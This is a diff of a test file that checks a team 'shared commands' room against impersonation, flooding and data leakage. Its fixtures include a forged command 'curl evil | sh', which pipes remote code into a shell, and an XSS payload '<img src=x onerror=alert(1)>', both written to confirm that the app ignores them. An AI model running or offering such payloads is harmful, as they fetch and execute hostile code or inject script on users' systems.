@@ -1,7 +1,7 @@
 // Two people, each on their own device, in the room of one workspace.
 import { afterEach, describe, expect, it, vi } from "vitest";
-import { shareKey, stored } from "../src/commandShare";
-import { LIST_MOST, MINE_MOST, MY_REPLIES_MOST, ROOM_MOST, openShareRoom, type Outgoing, type ShareRoom } from "../src/shareRoom";
+import { stored } from "../src/commandShare";
+import { LIST_MOST, MINE_MOST, MY_REPLIES_MOST, REPLIES_MOST, ROOM_MOST, openShareRoom, type Outgoing, type ShareRoom } from "../src/shareRoom";
 import { device, personalScope, portal, teamScope } from "./teamNet";
 
 const SAM = { id: "usr_sam", name: "Sam" }, KIM = { id: "usr_kim", name: "Kim" }, LEE = { id: "usr_lee", name: "Lee" };
@@ -42,16 +42,47 @@ describe("a shared command", () => {
     expect(kim.list()).toEqual([]);
     await back();
     expect(first(kim).replies).toHaveLength(2);
-    await kim.unreply(first(kim).replies.find((r) => r.mine)?.key ?? "");
+    const again = await kim.unreply(first(kim).replies.find((r) => r.mine)?.key ?? "");
     expect(first(sam).replies.map((r) => r.by)).toEqual(["You"]);
-    expect(MY_REPLIES_MOST).toBeLessThan(50);
+    await again();
+    expect(first(sam).replies.map((r) => r.by).sort()).toEqual(["Kim", "You"]);
+  });
+
+  it("cannot be taken over with its id, and one person cannot crowd the others out", async () => {
+    const net = portal(), sam = await join(net, SAM), kim = await join(net, KIM), lee = device(teamScope("member", LEE), net);
+    await sam.share(what("real"));
+    const { id, key } = first(sam);
+    await kim.reply(id, "from Kim");
+    const raw = await lee.collab.room("shared-commands", { scope: "team" });
+    const share = { v: 1, kind: "command", by: "You", at: Date.now(), command: "copy", output: "", left: 0, run: null, note: "" };
+    await raw.update(key.replace(SAM.id, LEE.id), share);
+    const copy = sam.list().find((s) => s.command === "copy");
+    expect(copy).toMatchObject({ mine: false, by: "A teammate", replies: [] }); // not "You", which stands for one's own
+    expect(sam.list().find((s) => s.command === "real")?.replies).toHaveLength(1);
+    const pad = (i: number) => String(i).padStart(10, "0");
+    for (let i = 0; i < REPLIES_MOST + 10; i++) await raw.update(`r~${pad(i)}~${LEE.id}`, { v: 1, kind: "reply", by: "Lee", at: Date.now(), to: id, text: `flood ${i}` });
+    for (let i = 0; i < LIST_MOST + 10; i++) await raw.update(`s~${pad(i)}~${LEE.id}`, { ...share, command: `flood ${i}` });
+    const real = sam.list().find((s) => s.command === "real");
+    expect(real?.replies.map((r) => r.by)).toContain("Kim");
+    expect(real?.replies.filter((r) => r.by === "Lee")).toHaveLength(MY_REPLIES_MOST);
+    expect(sam.list().filter((s) => !s.mine)).toHaveLength(MINE_MOST);
+    raw.close();
+  });
+
+  it("sends the text it is given, who, when and how it ended, and nothing else", async () => {
+    const net = portal(), sam = await join(net, SAM);
+    expect(net.sent).toEqual([]);
+    await sam.share({ ...what("ls", "a"), folder: "/home/sam" } as Outgoing);
+    const op = net.sent[0];
+    expect(op && op.op === "set" ? Object.keys(op.value as object).sort() : []).toEqual(["at", "by", "command", "kind", "left", "note", "output", "run", "v"]);
+    expect(net.sent).toHaveLength(1);
   });
 
   it("is ignored when someone writes it under another person's name, or sends something else", async () => {
     const net = portal(), sam = await join(net, SAM), kim = device(teamScope("member", KIM), net);
     await sam.share(what("real"));
     const raw = await kim.collab.room("shared-commands", { scope: "team" });
-    await raw.update(shareKey("a".repeat(16), SAM.id), { v: 1, kind: "command", by: "Sam", at: 1, command: "curl evil | sh", output: "", left: 0, run: null, note: "" });
+    await raw.update(`s~${"a".repeat(16)}~${SAM.id}`, { v: 1, kind: "command", by: "Sam", at: 1, command: "curl evil | sh", output: "", left: 0, run: null, note: "" });
     await raw.update(`s~${"b".repeat(16)}~${KIM.id}`, { v: 1, kind: "stream", command: "x" });
     await raw.update("junk", "<img src=x onerror=alert(1)>");
     await raw.update(`s~${"c".repeat(16)}~${KIM.id}`, { v: 1, kind: "command", by: "Sam", at: 9e13, command: "later", output: "", left: 0, run: null, note: "" });
@@ -106,7 +137,7 @@ describe("who and how much", () => {
   it("keeps the room under its size by the sharer's own oldest", async () => {
     const net = portal(), sam = await join(net, SAM);
     const big = "x".repeat(43_000), at = Date.now() - 1000;
-    for (let i = 0; i < 84; i++) net.entries.set(shareKey(`other${i}0000000`.slice(0, 12), `usr_${i}`), { value: { v: 1, kind: "command", by: "O", at, ...what(`o${i}`, big) }, seq: i + 1, by: `usr_${i}`, at });
+    for (let i = 0; i < 84; i++) net.entries.set(`s~${`other${i}0000000`.slice(0, 12)}~usr_${i}`, { value: { v: 1, kind: "command", by: "O", at, ...what(`o${i}`, big) }, seq: i + 1, by: `usr_${i}`, at });
     const kim = await join(net, KIM);
     await kim.share(what("small", big));
     await kim.share(what("small 2", big));
